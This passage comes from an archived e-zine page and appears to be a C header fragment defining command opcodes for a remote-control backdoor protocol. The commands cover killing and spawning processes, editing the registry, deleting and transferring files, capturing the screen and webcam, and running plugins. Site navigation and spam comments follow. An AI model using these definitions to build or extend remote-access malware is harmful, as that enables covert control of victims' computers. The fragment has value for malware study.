+#define TYPE_APPDEL 0x0F 
+#define TYPE_APPLIST 0x3F 
+
+ /* network commands */ 
+#define TYPE_NETEXPORTADD 0x10 
+#define TYPE_NETEXPORTDELETE 0x11 
+#define TYPE_NETEXPORTLIST 0x12 
+#define TYPE_NETVIEW 0x39 
+#define TYPE_NETUSE 0x3A 
+#define TYPE_NETDELETE 0x3B 
+#define TYPE_NETCONNECTIONS 0x3C 
+
+ /* process/registry commands */ 
+#define TYPE_PROCESSLIST 0x20 
+#define TYPE_PROCESSKILL 0x21 
+#define TYPE_PROCESSSPAWN 0x22 
+#define TYPE_REGISTRYCREATEKEY 0x23 
+#define TYPE_REGISTRYSETVALUE 0x24 
+#define TYPE_REGISTRYDELETEKEY 0x25 
+#define TYPE_REGISTRYDELETEVALUE 0x0A 
+#define TYPE_REGISTRYENUMKEYS 0x26 
+#define TYPE_REGISTRYENUMVALS 0x27 
+
+/* mm commands */ 
+#define TYPE_MMCAPFRAME 0x28 
+#define TYPE_MMCAPAVI   0x29 
+#define TYPE_MMPLAYSOUND  0x2A 
+#define TYPE_MMLISTCAPS 0x2B 
+#define TYPE_MMCAPSCREEN 0x2C 
+
+ /* file/directory commands */ 
+#define TYPE_DIRECTORYLIST 0x31 
+#define TYPE_FILEFIND 0x34 
+#define TYPE_FILEDELETE 0x35 
+#define TYPE_FILEVIEW 0x36 
+#define TYPE_FILERENAME 0x37 
+#define TYPE_FILECOPY 0x38 
+#define TYPE_DIRECTORYMAKE 0x3D 
+#define TYPE_DIRECTORYDELETE 0x3E 
+#define TYPE_FILEFREEZE 0x17 
+#define TYPE_FILEMELT 0x18 
+
+#define TYPE_HTTPENABLE 0x14 
+#define TYPE_HTTPDISABLE 0x15 
+
+#define TYPE_TCPFILESEND 0x2d 
+#define TYPE_TCPFILERECEIVE 0x2e 
+
+#define TYPE_RESOLVEHOST 0x16 
+
+#define TYPE_PLUGINEXECUTE 0x19 
+#define TYPE_PLUGINLIST 0x2f 
+#define TYPE_PLUGINKILL 0x30 
+
+/* flags for type */ 
+#define PARTIAL_PACKET 0x80 
+#define CONTINUED_PACKET 0x40
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Tyrone v1.0
+In our honest opinion
+@eZine • 2 years ago
+Tyrone 04 Article 15
+Tyrone
+@eZine • 6 years ago
+Tyrone 04 Article 14
+Tyrone
+@eZine • 6 years ago
+Tyrone 04 Article 13
+Tyrone
+@eZine • 6 years ago
+Tyrone 04 Article 12
+Tyrone
+@eZine • 6 years ago
+Tyrone 04 Article 11
+Tyrone
+@eZine • 6 years ago
+Tyrone 04 Article 10
+Tyrone
+@eZine • 6 years ago
+Tyrone 04 Article 09
+Tyrone
+@eZine • 6 years ago
+Tyrone 04 Article 08
+Tyrone
+@eZine • 6 years ago
+Tyrone 01
+Tyrone
+@eZine • 6 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 9 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 10 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 10 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 16 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
